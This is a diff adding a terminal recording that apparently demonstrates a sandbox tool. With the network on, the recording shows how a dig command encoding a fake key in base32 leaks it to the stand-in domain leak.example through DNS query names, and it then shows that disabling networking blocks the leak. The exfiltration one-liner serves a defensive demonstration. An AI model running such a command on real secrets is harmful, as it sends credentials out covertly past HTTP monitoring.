@@ -1,0 +1,12 @@
+{"version": 2, "width": 80, "height": 24, "timestamp": 1798327087, "idle_time_limit": 2.0, "env": {"SHELL": "/bin/bash", "TERM": "xterm-256color"}}
+[0.446939, "o", "\r\n\u001b[33m# host: watch DNS on port 53 (interface, direction, name only)\u001b[0m\r\n"]
+[1.94977, "o", "\r\n\u001b[1m$ sudo tcpdump -nli any port 53 2>/dev/null | awk '/leak/ {print $2, $3, $(NF-1); fflush()}' &\u001b[0m\r\n"]
+[4.956097, "o", "\r\n\u001b[33m# bottle, step 4 (network on): encode the fake key as a host name\u001b[0m\r\n"]
+[6.458441, "o", "\r\n\u001b[1m$ bottle.sh --step 4 -- sh -c 'dig +short +tries=1 +time=2 $(base32 -w0 < fake.key | tr -d =).leak.example'\u001b[0m\r\n"]
+[7.598103, "o", "tap0 Out MZQWWZJNHBQTCYJQGE3WGODBMUZTANJZHE4DSOBYHFQWGY3CMU4TGOJX.leak.example.\r\n"]
+[9.984105, "o", "\r\n\u001b[33m# tcpdump shows the fake secret in the query name. no HTTP request was necessary\u001b[0m\r\n"]
+[11.486604, "o", "\r\n\u001b[33m# the fix: no network in the bottle (step 5). a resolver outside refuses unknown names\u001b[0m\r\n"]
+[12.991348, "o", "\r\n\u001b[1m$ bottle.sh --step 5 -- sh -c 'dig +short +tries=1 +time=2 $(base32 -w0 < fake.key | tr -d =).leak.example'\u001b[0m\r\n"]
+[14.059547, "o", ";; UDP setup with 10.0.2.3#53(10.0.2.3) for MZQWWZJNHBQTCYJQGE3WGODBMUZTANJZHE4DSOBYHFQWGY3CMU4TGOJX.leak.example failed: network unreachable.\r\n"]
+[14.059964, "o", ";; UDP setup with 1.1.1.1#53(1.1.1.1) for MZQWWZJNHBQTCYJQGE3WGODBMUZTANJZHE4DSOBYHFQWGY3CMU4TGOJX.leak.example failed: network unreachable.\r\n;; UDP setup with 9.9.9.9#53(9.9.9.9) for MZQWWZJNHBQTCYJQGE3WGODBMUZTANJZHE4DSOBYHFQWGY3CMU4TGOJX.leak.example failed: network unreachable.\r\n;; no servers could be reached\r\n"]
+[16.076262, "o", "\r\n\u001b[33m# the bottle cannot send the query: no new leak.example line\u001b[0m\r\n"]
